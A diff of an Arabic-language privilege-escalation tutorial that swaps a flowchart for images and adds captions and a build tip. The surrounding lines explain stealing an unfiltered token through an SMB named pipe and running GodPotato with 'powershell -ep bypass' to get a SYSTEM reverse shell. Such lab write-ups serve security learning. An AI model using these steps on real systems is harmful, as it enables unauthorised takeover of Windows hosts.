@@ -1016,15 +1016,8 @@ whoami /priv              # دلوقتي SeImpersonatePrivilege ظاهر
 
 📌 **ليه بتنفع:** لما الخدمة بتبدأ، ويندوز بيعمل logon session للحساب، و **LSASS** بيحتفظ بأول token اتعمل فيها. الـ token ده هو الأصلي قبل الفلترة. لما تفتح named pipe عن طريق `\\localhost\pipe\...` الاتصال بيعدّي على **SMB**، والـ SMB client شغال في الـ kernel وبيعمل authentication بالـ token المحفوظ للـ session، مش بالـ token بتاع الـ process بتاعك. فلما الـ pipe بتاعك يعمل impersonate للـ client، بتاخد الـ token الأصلي.
 
-```mermaid
-flowchart TD
-    A[Shell بحساب svc_sql<br/>token متفلتر] --> B[اعمل named pipe واستنى اتصال]
-    B --> C["افتحه من localhost عن طريق SMB"]
-    C --> D[الـ kernel بيستخدم الـ token الأصلي<br/>المحفوظ في LSASS]
-    D --> E[Impersonate للـ client<br/>= token فيه SeImpersonate]
-    E --> F[شغّل GodPotato بالـ token ده]
-    F --> S[NT AUTHORITY\SYSTEM]
-```
+![مسار السيناريو خطوة بخطوة](images/diag-lpe-pipe-flow-ar.png)
+*المسار كله: أول 3 خطوات بالـ token المتفلتر، ومن الخطوة 4 معاك الـ token الأصلي اللي فيه SeImpersonate*
 
 #### 1) جهّز الـ module على جهازك وانقله
 
@@ -1043,6 +1036,8 @@ cd .\<VERSION>            # فولدر باسم الإصدار، مثلًا 2.0.
 Import-Module .\NtObjectManager.psm1
 ```
 
+💡 **لو PowerShell Gallery مش متاح:** اعمل build للـ module بنفسك من الـ repo في Visual Studio بإعداد **Release**.
+
 #### 2) هات الـ token الأصلي
 
 ```powershell
@@ -1059,6 +1054,9 @@ $token.Privileges | ft Name, Attributes, DisplayName
 
 📌 **الشرح:** `New-NtNamedPipeFile` بيعمل الـ pipe، و`Start-Job` بيخليه يستنى في الخلفية عشان الـ shell ميقفش، و`Get-NtFile` هو الـ client اللي بيتصل. `Impersonate()` بينتحل الـ client، و`Get-NtToken -Impersonation` بياخد نسخة من الـ token. لو كتبت `\\.\pipe\` بدل `\\localhost\pipe\` في الاتصال، مش هيعدّي على SMB ومش هتاخد الـ token الأصلي.
 
+![الـ token قبل وبعد الـ named pipe](images/diag-lpe-pipe-tokens.png)
+*نفس الحساب بـ token مختلف: الـ shell من غير SeImpersonate، والـ token الراجع من الـ pipe فيه (رسم توضيحي، والـ output مختصر من مقال 0xdf)*
+
 #### 3) جرّب الـ token وبعدين SYSTEM
 
 ```powershell
@@ -1073,6 +1071,9 @@ New-Win32Process -CommandLine 'C:\ProgramData\gp.exe -cmd "powershell -ep bypass
 ```
 
 📌 **الشرح:** `New-Win32Process -Token` بيشغّل process جديد بالـ token الأصلي، والـ shell الأول بيفضل متفلتر. عشان كده GodPotato لازم يتشغّل من هنا بالـ `-Token`، مش من الـ shell مباشرةً. الـ reverse shell بيوصلك كـ `nt authority\system`.
+
+![من الـ token لـ SYSTEM](images/diag-lpe-pipe-system.png)
+*GodPotato بيشتغل بالـ token الراجع، والـ reverse shell بيوصل كـ SYSTEM (رسم توضيحي، والـ output مختصر من مقال 0xdf)*
 
 #### بديل: لو معاك باسورد الحساب
 
